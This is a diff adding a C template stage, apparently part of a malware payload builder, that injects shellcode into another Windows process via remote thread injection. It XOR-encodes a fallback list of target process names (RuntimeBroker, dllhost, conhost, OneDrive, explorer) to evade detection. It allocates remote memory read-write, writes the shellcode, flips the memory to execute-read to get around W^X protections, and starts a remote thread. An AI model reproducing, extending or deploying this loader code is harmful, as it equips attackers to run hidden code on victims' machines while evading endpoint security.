@@ -1,0 +1,134 @@
+// Slot 4: Remote Thread Injection (TRUE from Offensive-Panda)
+// Classic injection with RW -> RX memory protection (bypass W^X)
+// Memory injection pipeline: open_target -> alloc_buffer(RW) -> write_buffer -> protect_buffer(RX) -> spawn_thread
+// Note: get_process_id is in common_utils.cpp.j2
+
+void run_stage_4(PayloadContext* ctx) {
+    DBG("[STAGE_4: Remote Thread Injection (TRUE with RW->RX)]\n");
+
+#if HAS_SHELLCODE
+    if (!ctx->ready) {
+        DBG("[DEBUG] Shellcode not ready from Slot 1\n");
+        return;
+    }
+    unsigned char* shellcode = ctx->shellcode;
+    size_t shellcode_size = ctx->shellcode_size;
+
+    // Fallback list of target processes (non-PPL on Windows 11) with user-configured target first
+    const char* target_cfg = "{{ target_process }}";
+    char proc_name[MAX_PATH];
+    if (target_cfg && target_cfg[0] != '\0' && target_cfg[0] != '{') {
+        strncpy(proc_name, target_cfg, sizeof(proc_name) - 5);
+        proc_name[sizeof(proc_name) - 5] = '\0';
+    } else {
+        // "RuntimeBroker.exe" - Key 0x5B
+        const unsigned char enc_rt[] = { 0x09, 0x2e, 0x35, 0x2f, 0x32, 0x36, 0x3e, 0x19, 0x29, 0x34, 0x30, 0x3e, 0x29, 0x75, 0x3e, 0x23, 0x3e };
+        decode_str_simple(proc_name, enc_rt, sizeof(enc_rt), 0x5B);
+    }
+    if (!strstr(proc_name, ".exe") && !strstr(proc_name, ".EXE")) {
+        strcat(proc_name, ".exe");
+    }
+
+    // RuntimeBroker / dllhost / conhost / OneDrive / explorer - Key 0x5B (Bảng D)
+    const unsigned char enc_rtbrk[]   = { 0x09, 0x2e, 0x35, 0x2f, 0x32, 0x36, 0x3e, 0x19, 0x29, 0x34, 0x30, 0x3e, 0x29, 0x75, 0x3e, 0x23, 0x3e };
+    const unsigned char enc_dllhost[] = { 0x3f, 0x37, 0x37, 0x33, 0x34, 0x28, 0x2f, 0x75, 0x3e, 0x23, 0x3e };
+    const unsigned char enc_conhost[] = { 0x38, 0x34, 0x35, 0x33, 0x34, 0x28, 0x2f, 0x75, 0x3e, 0x23, 0x3e };
+    const unsigned char enc_onedrive[] = { 0x14, 0x35, 0x3e, 0x1f, 0x29, 0x32, 0x2d, 0x3e, 0x75, 0x3e, 0x23, 0x3e };
+    const unsigned char enc_explorer[] = { 0x3e, 0x23, 0x2b, 0x37, 0x34, 0x29, 0x3e, 0x29, 0x75, 0x3e, 0x23, 0x3e };
+    static char cand_buf[5][MAX_PATH];
+    decode_str_simple(cand_buf[0], enc_rtbrk,    sizeof(enc_rtbrk),    0x5B);
+    decode_str_simple(cand_buf[1], enc_dllhost,  sizeof(enc_dllhost),  0x5B);
+    decode_str_simple(cand_buf[2], enc_conhost,  sizeof(enc_conhost),  0x5B);
+    decode_str_simple(cand_buf[3], enc_onedrive, sizeof(enc_onedrive), 0x5B);
+    decode_str_simple(cand_buf[4], enc_explorer, sizeof(enc_explorer), 0x5B);
+
+    const char* candidates[6];
+    int num_candidates = 0;
+    candidates[num_candidates++] = proc_name;
+    candidates[num_candidates++] = cand_buf[0];   // RuntimeBroker.exe - Win11, không PPL
+    candidates[num_candidates++] = cand_buf[1];   // dllhost.exe - COM surrogate
+    candidates[num_candidates++] = cand_buf[2];   // conhost.exe
+    candidates[num_candidates++] = cand_buf[3];   // OneDrive.exe - nếu có cài
+    candidates[num_candidates++] = cand_buf[4];   // explorer.exe - last resort
+
+    DWORD pid = 0;
+    HANDLE hProcess = NULL;
+
+    // Try each candidate with limited rights (avoid PPL issues)
+    for (int i = 0; i < num_candidates; i++) {
+        DWORD candidate_pid = get_process_id(candidates[i]);
+        if (!candidate_pid) {
+            DBG("[DEBUG] %s not found, trying next candidate\n", candidates[i]);
+            continue;
+        }
+
+        DBG("[DEBUG] %s found (PID: %d), attempting OpenProcess\n", candidates[i], candidate_pid);
+
+        // Use limited rights instead of PROCESS_ALL_ACCESS
+        DWORD rights = PROCESS_CREATE_THREAD | PROCESS_VM_OPERATION | PROCESS_VM_WRITE | PROCESS_QUERY_INFORMATION;
+        HANDLE hCandidate = ctx->open_target(rights, candidate_pid);
+        if (hCandidate) {
+            pid = candidate_pid;
+            hProcess = hCandidate;
+            DBG("[DEBUG] Successfully opened %s with limited rights\n", candidates[i]);
+            break;
+        } else {
+            DBG("[DEBUG] OpenProcess failed for %s: %d, trying next candidate\n", candidates[i], GetLastError());
+        }
+    }
+
+    if (!pid || !hProcess) {
+        DBG("[DEBUG] No suitable target process found\n");
+        return;
+    }
+
+    DBG("[DEBUG] Using target process (PID: %d)\n", pid);
+
+    // Step 1: Allocate remote memory with PAGE_READWRITE (RW)
+    LPVOID remoteMemory = ctx->alloc_buffer(hProcess, shellcode_size, PAGE_READWRITE);
+    if (!remoteMemory) {
+        DBG("[DEBUG] alloc_buffer failed: %d\n", GetLastError());
+        CloseHandle(hProcess);
+        return;
+    }
+
+    DBG("[DEBUG] Memory allocated at %p (PAGE_READWRITE)\n", remoteMemory);
+
+    // Step 2: Write shellcode into allocated buffer
+    if (!ctx->write_buffer(hProcess, remoteMemory, shellcode, shellcode_size)) {
+        DBG("[DEBUG] write_buffer failed: %d\n", GetLastError());
+        if (ctx->free_buffer) ctx->free_buffer(hProcess, remoteMemory);
+        CloseHandle(hProcess);
+        return;
+    }
+
+    DBG("[DEBUG] Shellcode written (%zu bytes)\n", shellcode_size);
+
+    // Step 3: Change protection to PAGE_EXECUTE_READ (RX) - bypass W^X
+    DWORD oldProtect = 0;
+    if (!ctx->protect_buffer(hProcess, remoteMemory, shellcode_size, PAGE_EXECUTE_READ, &oldProtect)) {
+        DBG("[DEBUG] protect_buffer failed: %d\n", GetLastError());
+        if (ctx->free_buffer) ctx->free_buffer(hProcess, remoteMemory);
+        CloseHandle(hProcess);
+        return;
+    }
+
+    DBG("[DEBUG] Memory protection changed to PAGE_EXECUTE_READ (bypass W^X)\n");
+
+    // Step 4: Spawn remote thread
+    HANDLE hThread = ctx->spawn_thread(hProcess, remoteMemory, NULL);
+    if (hThread) {
+        DBG("[DEBUG] Remote thread created\n");
+        ctx->stage_4_ok = true;
+        CloseHandle(hThread);
+    } else {
+        DBG("[DEBUG] spawn_thread failed: %d\n", GetLastError());
+        if (ctx->free_buffer) ctx->free_buffer(hProcess, remoteMemory);
+    }
+
+    CloseHandle(hProcess);
+#else
+    DBG("[STAGE_4: No shellcode to inject - pipeline smoke test mode]\n");
+    ctx->stage_4_ok = true;
+#endif
+}
